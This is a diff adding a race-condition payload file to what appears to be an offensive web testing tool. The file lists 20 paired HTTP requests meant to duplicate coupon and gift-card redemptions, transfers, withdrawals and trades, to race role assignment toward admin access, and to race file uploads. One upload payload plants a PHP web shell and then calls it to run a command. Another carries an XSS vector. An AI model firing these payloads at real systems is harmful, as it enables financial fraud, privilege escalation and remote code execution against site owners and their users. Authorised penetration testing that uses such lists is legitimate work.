@@ -1,0 +1,40 @@
+# ======================================================
+# Race Condition Payloads - TOCTOU & Concurrency Testing
+# Description: Coupon abuse, like/unlike race, account creation race, session management race, file upload race
+# Count: 20 payloads
+# Usage: qaher -target URL -payload payloads/race_condition.txt -type race
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|attack_type|vector|severity
+
+# ========== Coupon/Gift Card Abuse (4) ==========
+POST /api/v1/coupon/redeem HTTP/1.1\nContent-Type: application/json\n\n{"code":"FREE100"}\n\nPOST /api/v1/coupon/redeem HTTP/1.1\nContent-Type: application/json\n\n{"code":"FREE100"}|coupon|duplicate_redeem|critical
+POST /api/v1/giftcard/use HTTP/1.1\nContent-Type: application/json\n\n{"code":"GC-1234"}\n\nPOST /api/v1/giftcard/use HTTP/1.1\nContent-Type: application/json\n\n{"code":"GC-1234"}|giftcard|parallel_use|critical
+POST /api/v1/promo/apply HTTP/1.1\n{"code":"PROMO50"}\nPOST /api/v1/promo/apply HTTP/1.1\n{"code":"PROMO50"}|promo|concurrent_apply|critical
+POST /api/v1/checkout HTTP/1.1\n{"coupon":"SAVE20","items":[{"id":1,"price":100}]}\nPOST /api/v1/checkout HTTP/1.1\n{"coupon":"SAVE20","items":[{"id":1,"price":100}]}|checkout|race_checkout|critical
+
+# ========== Like/Unlike Race (3) ==========
+POST /api/v1/post/like HTTP/1.1\n{"post_id":1}\nPOST /api/v1/post/like HTTP/1.1\n{"post_id":1}|like|double_like|high
+POST /api/v1/post/unlike HTTP/1.1\n{"post_id":1}\nPOST /api/v1/post/like HTTP/1.1\n{"post_id":1}|like|like_unlike|high
+POST /api/v1/vote HTTP/1.1\n{"post_id":1,"direction":"up"}\nPOST /api/v1/vote HTTP/1.1\n{"post_id":1,"direction":"up"}|vote|double_vote|high
+
+# ========== Account Creation Race (3) ==========
+POST /api/v1/register HTTP/1.1\n{"username":"raceuser","email":"race@test.com"}\nPOST /api/v1/register HTTP/1.1\n{"username":"raceuser","email":"race@test.com"}|register|concurrent_signup|high
+POST /api/v1/user/email HTTP/1.1\n{"email":"new@test.com"}\nPOST /api/v1/user/email HTTP/1.1\n{"email":"new@test.com"}|register|email_race|high
+POST /api/v1/account/create HTTP/1.1\n{"username":"racer"}\nPOST /api/v1/account/create HTTP/1.1\n{"username":"racer"}|register|parallel_create|high
+
+# ========== Session/RBAC Race (3) ==========
+POST /api/v1/role/assign HTTP/1.1\n{"user_id":2,"role":"admin"}\nGET /api/v1/admin/users|rbac|role_escalation_race|critical
+POST /api/v1/user/upgrade HTTP/1.1\n{"tier":"premium"}\nGET /api/v1/premium/content|rbac|tier_escalation|critical
+POST /api/v1/session/logout HTTP/1.1\nPOST /api/v1/session/refresh HTTP/1.1|session|logout_refresh|high
+
+# ========== File Upload Race (3) ==========
+POST /api/v1/upload HTTP/1.1\nContent-Type: multipart/form-data; boundary=xxx\n\n--xxx\nContent-Disposition: form-data; name="file"; filename="evil.php"\n\n<?php system($_GET['cmd']); ?>\n--xxx--\n\nGET /uploads/evil.php?cmd=id|upload|php_upload_race|critical
+POST /api/v1/avatar HTTP/1.1\nContent-Type: multipart/form-data; boundary=yyy\n\n--yyy\nContent-Disposition: form-data; name="file"\n\n<img src=x onerror=alert(1)>\n--yyy--|upload|avatar_xss_race|high
+POST /api/v1/import HTTP/1.1\nContent-Type: application/json\n\n{"data":"test"}\nDELETE /api/v1/import/1|import|import_delete_race|high
+
+# ========== Financial Race (4) ==========
+POST /api/v1/transfer HTTP/1.1\n{"from":"a","to":"b","amount":100}\nPOST /api/v1/transfer HTTP/1.1\n{"from":"a","to":"b","amount":100}|transfer|double_transfer|critical
+POST /api/v1/withdraw HTTP/1.1\n{"amount":1000}\nPOST /api/v1/withdraw HTTP/1.1\n{"amount":1000}|withdraw|parallel_withdraw|critical
+POST /api/v1/deposit HTTP/1.1\n{"amount":500}\nGET /api/v1/balance|deposit|deposit_balance_race|high
+POST /api/v1/trade/buy HTTP/1.1\n{"symbol":"AAPL","qty":100,"price":150}\nPOST /api/v1/trade/buy HTTP/1.1\n{"symbol":"AAPL","qty":100,"price":150}|trade|double_trade|critical
